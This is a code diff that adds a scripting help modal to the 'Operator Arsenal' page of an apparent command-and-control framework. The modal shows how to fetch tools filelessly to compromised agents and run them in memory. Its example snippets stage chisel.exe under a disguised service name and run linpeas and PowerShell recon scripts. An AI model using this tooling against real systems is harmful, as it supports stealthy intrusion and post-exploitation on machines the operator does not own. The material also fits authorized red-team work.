@@ -11,7 +11,11 @@
             <h1 class="text-2xl font-bold tracking-tight text-slate-100">Operator Arsenal</h1>
             <p class="text-sm text-slate-400 mt-0.5">Stage post-exploitation binaries, scripts, and tools for rapid deployment to agents</p>
         </div>
-        <div>
+        <div class="flex items-center gap-2.5">
+            <button type="button" id="arsenalHelpBtn" class="tactical-btn-secondary" data-modal-target="#arsenalHelpModal" title="How to use Arsenal scripting">
+                {{ icon('help', 'w-4 h-4 text-cyan-400') }}
+                <span>Scripting Help</span>
+            </button>
             <button type="button" class="tactical-btn-primary" data-modal-target="#uploadModal">
                 {{ icon('upload', 'w-4 h-4') }}
                 <span>Upload to Arsenal</span>
@@ -111,6 +115,134 @@
         </form>
     </div>
 </div>
+
+<!-- Scripting Help Modal -->
+<div class="glycon-modal modal fixed inset-0 z-50 hidden items-center justify-center p-4 bg-slate-950/80 backdrop-blur-sm" id="arsenalHelpModal" tabindex="-1" aria-hidden="true">
+    <div class="bg-slate-900 border border-slate-800 rounded-2xl shadow-2xl max-w-4xl w-full overflow-hidden">
+        <div class="px-6 py-4 border-b border-slate-800 flex items-center justify-between gap-4 bg-slate-950/50">
+            <div class="flex items-center gap-2.5">
+                <span class="text-cyan-400">{{ icon('help', 'w-5 h-5') }}</span>
+                <div>
+                    <h3 class="text-base font-semibold text-slate-100">Arsenal Scripting &amp; Auto-Fetch Runtime Guide</h3>
+                    <p class="text-xs text-slate-400">How Python scripts executed on agents automatically bundle, import, stage, and run files from Operator Arsenal</p>
+                </div>
+            </div>
+            <div class="flex items-center gap-3 shrink-0">
+                <span class="hidden sm:inline-flex px-2.5 py-0.5 text-xs font-mono rounded-full bg-cyan-500/15 text-cyan-300 border border-cyan-500/30">Zero-Config Runtime</span>
+                <button type="button" data-modal-close class="text-slate-400 hover:text-slate-100 p-1.5 rounded-lg hover:bg-slate-800" aria-label="Close help">
+                    {{ icon('close', 'w-5 h-5') }}
+                </button>
+            </div>
+        </div>
+        <div class="p-6 space-y-5 max-h-[78vh] overflow-y-auto">
+            <div class="grid grid-cols-1 md:grid-cols-3 gap-4 text-xs">
+                <div class="p-3.5 rounded-xl bg-slate-950/70 border border-slate-800 space-y-1.5">
+                    <div class="flex items-center gap-2 font-semibold text-emerald-400">
+                        {{ icon('shield', 'w-4 h-4') }}
+                        <span>1. Automatic Pre-Bundling (In-Memory)</span>
+                    </div>
+                    <p class="text-slate-300 leading-relaxed">
+                        When you dispatch a Python task (<code class="text-cyan-300">memory</code>, <code class="text-cyan-300">subprocess</code>, or <code class="text-cyan-300">background</code>), C2 automatically scans your script for <code class="text-emerald-300"># @arsenal:</code> tags, <code class="text-emerald-300">import &lt;script&gt;</code> statements, and <code class="text-emerald-300">arsenal_*()</code> calls, embedding matching Arsenal files directly into the encrypted task payload.
+                    </p>
+                </div>
+                <div class="p-3.5 rounded-xl bg-slate-950/70 border border-slate-800 space-y-1.5">
+                    <div class="flex items-center gap-2 font-semibold text-cyan-400">
+                        {{ icon('plug', 'w-4 h-4') }}
+                        <span>2. Encrypted On-Demand C2 Pull</span>
+                    </div>
+                    <p class="text-slate-300 leading-relaxed">
+                        If a script computes a filename dynamically at runtime (not pre-bundled), calling any <code class="text-cyan-300">arsenal_*()</code> helper or importing an Arsenal <code class="text-cyan-300">.py</code> module transparently pulls the file over AES-CBC from <code class="text-slate-200">/api/arsenal/agent_fetch</code> without requiring browser session cookies.
+                    </p>
+                </div>
+                <div class="p-3.5 rounded-xl bg-slate-950/70 border border-slate-800 space-y-1.5">
+                    <div class="flex items-center gap-2 font-semibold text-amber-400">
+                        {{ icon('tools', 'w-4 h-4') }}
+                        <span>3. Built-In Helper Functions</span>
+                    </div>
+                    <ul class="text-slate-300 space-y-1 font-mono text-[11px]">
+                        <li><span class="text-emerald-400">import my_mod</span> &mdash; Fileless import of <code class="text-slate-200">my_mod.py</code></li>
+                        <li><span class="text-emerald-400">arsenal_exec("s.py", args=...)</span> &mdash; Run Python in RAM</li>
+                        <li><span class="text-emerald-400">arsenal_shell("s.sh|.ps1|.bat")</span> &mdash; Run shell script</li>
+                        <li><span class="text-emerald-400">arsenal_stage("tool.exe")</span> &mdash; Drop file &amp; get path</li>
+                        <li><span class="text-emerald-400">arsenal_read("cfg.json")</span> &mdash; Read text in memory</li>
+                        <li><span class="text-emerald-400">arsenal_bytes("sc.bin")</span> &mdash; Read raw bytes in RAM</li>
+                    </ul>
+                </div>
+            </div>
+
+            <div class="grid grid-cols-1 lg:grid-cols-2 gap-4">
+                <!-- Example 1 -->
+                <div class="rounded-xl bg-slate-950 border border-slate-800 overflow-hidden">
+                    <div class="px-3.5 py-2 bg-slate-900/90 border-b border-slate-800 flex items-center justify-between gap-2">
+                        <span class="text-xs font-semibold text-slate-200">Example A: Import or Chain Other Python Scripts in Memory</span>
+                        <button type="button" class="tactical-btn-secondary py-1 px-2 text-[11px] shrink-0" onclick="copyArsenalSnippet('arsenalSnippet1')">
+                            {{ icon('copy', 'w-3.5 h-3.5') }}
+                            <span>Copy</span>
+                        </button>
+                    </div>
+                    <pre id="arsenalSnippet1" class="p-3.5 text-xs font-mono text-slate-200 overflow-x-auto leading-relaxed"># @arsenal: helper_utils.py, enum_domain.py
+import helper_utils  # Loaded filelessly from Arsenal (helper_utils.py)
+
+print("[*] Running helper function from Arsenal module:")
+info = helper_utils.collect_host_summary()
+print(info)
+
+# Or execute another Arsenal .py script directly in memory with CLI args:
+arsenal_exec("enum_domain.py", args="--quick --json")</pre>
+                </div>
+
+                <!-- Example 2 -->
+                <div class="rounded-xl bg-slate-950 border border-slate-800 overflow-hidden">
+                    <div class="px-3.5 py-2 bg-slate-900/90 border-b border-slate-800 flex items-center justify-between gap-2">
+                        <span class="text-xs font-semibold text-slate-200">Example B: Stage &amp; Execute Binaries or Read Raw Payloads</span>
+                        <button type="button" class="tactical-btn-secondary py-1 px-2 text-[11px] shrink-0" onclick="copyArsenalSnippet('arsenalSnippet2')">
+                            {{ icon('copy', 'w-3.5 h-3.5') }}
+                            <span>Copy</span>
+                        </button>
+                    </div>
+                    <pre id="arsenalSnippet2" class="p-3.5 text-xs font-mono text-slate-200 overflow-x-auto leading-relaxed"># @arsenal: chisel.exe, config.json
+import os, json, subprocess
+
+# 1. Read config or payload bytes directly in memory (never touches disk)
+cfg = json.loads(arsenal_read("config.json"))
+
+# 2. Stage binary from Arsenal to temp directory (or custom dest_dir)
+bin_path = arsenal_stage("chisel.exe", dest_name="svc_helper.exe")
+proc = subprocess.run([bin_path, "--version"], capture_output=True, text=True)
+print(f"Output: {proc.stdout.strip()}")
+try: os.remove(bin_path)
+except Exception: pass</pre>
+                </div>
+
+                <!-- Example 3 -->
+                <div class="rounded-xl bg-slate-950 border border-slate-800 overflow-hidden lg:col-span-2">
+                    <div class="px-3.5 py-2 bg-slate-900/90 border-b border-slate-800 flex items-center justify-between gap-2">
+                        <span class="text-xs font-semibold text-slate-200">Example C: Fetch &amp; Execute Shell / PowerShell / Batch Scripts from Arsenal</span>
+                        <button type="button" class="tactical-btn-secondary py-1 px-2 text-[11px] shrink-0" onclick="copyArsenalSnippet('arsenalSnippet3')">
+                            {{ icon('copy', 'w-3.5 h-3.5') }}
+                            <span>Copy</span>
+                        </button>
+                    </div>
+                    <pre id="arsenalSnippet3" class="p-3.5 text-xs font-mono text-slate-200 overflow-x-auto leading-relaxed"># @arsenal: linpeas.sh, recon.ps1
+# 1. Execute a Bash/sh script (.sh) or PowerShell script (.ps1) directly in memory and capture output:
+output = arsenal_shell("linpeas.sh", args="-q", timeout=120)
+print(output)
+
+# 2. Execute a PowerShell script (.ps1) or Batch script (.bat/.cmd) on Windows agents:
+ps_out = arsenal_shell("recon.ps1")
+print(ps_out)
+
+# 3. Or read raw shell script content / stage it to disk manually:
+raw_sh = arsenal_read("linpeas.sh")
+sh_path = arsenal_stage("linpeas.sh", executable=True)</pre>
+                </div>
+            </div>
+        </div>
+        <div class="px-6 py-3.5 bg-slate-950/60 border-t border-slate-800 flex items-center justify-end">
+            <button type="button" data-modal-close class="tactical-btn-secondary">Close</button>
+        </div>
+    </div>
+</div>
 {% endblock %}
 
 {% block extra_js %}
@@ -162,6 +294,14 @@ async function deleteArsenalFile(filename) {
     })
     .catch(() => {
         GlyconUI.toast('Error', 'Network error while deleting file', 'danger');
+    });
+}
+
+function copyArsenalSnippet(elementId) {
+    const el = document.getElementById(elementId);
+    if (!el) return;
+    navigator.clipboard.writeText(el.innerText).then(() => {
+        GlyconUI.toast('Copied', 'Arsenal code example copied to clipboard', 'success', 2000);
     });
 }
 </script>
